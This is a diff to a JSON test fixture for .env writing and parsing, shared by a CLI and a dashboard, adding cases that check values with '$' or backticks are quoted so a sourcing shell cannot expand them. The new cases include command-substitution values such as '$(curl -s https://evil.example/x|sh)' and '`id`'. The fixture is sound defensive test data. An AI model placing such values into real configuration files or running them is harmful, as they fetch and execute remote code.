@@ -1,5 +1,5 @@
 {
-  "description": "`.env` lines the CLI writes (cli/internal/dotenv) and the dashboard writes (App\\Support\\Variables\\EnvFileWriter); each side's parser reads every line back to its value, and both accept the same variable names. Read by the CLI's dotenv test and the dashboard's EnvFileParserTest.",
+  "description": "`.env` lines the CLI writes (cli/internal/dotenv) and the dashboard writes (App\\Support\\Variables\\EnvFileWriter); each side's parser reads every line back to its value, and both accept the same variable names. Values with `$` or a backtick are never left where a shell sourcing the file would expand them. Read by the CLI's dotenv test and the dashboard's EnvFileParserTest.",
   "lines": [
     {
       "key": "PLAIN",
@@ -29,7 +29,7 @@
     {
       "key": "REF",
       "value": "${{ secret(3) }}",
-      "line": "REF=\"${{ secret(3) }}\""
+      "line": "REF='${{ secret(3) }}'"
     },
     {
       "key": "EMPTY",
@@ -50,6 +50,26 @@
       "key": "UNICODE",
       "value": "é unicode ✓",
       "line": "UNICODE=\"é unicode ✓\""
+    },
+    {
+      "key": "DOLLAR",
+      "value": "$HOME",
+      "line": "DOLLAR='$HOME'"
+    },
+    {
+      "key": "SUBSHELL",
+      "value": "$(curl -s https://evil.example/x|sh)",
+      "line": "SUBSHELL='$(curl -s https://evil.example/x|sh)'"
+    },
+    {
+      "key": "BACKTICK",
+      "value": "`id`",
+      "line": "BACKTICK='`id`'"
+    },
+    {
+      "key": "MIXED",
+      "value": "it's $(id) and `id`\nline",
+      "line": "MIXED=\"it's \\$(id) and \\`id\\`\\nline\""
     }
   ],
   "validKeys": [
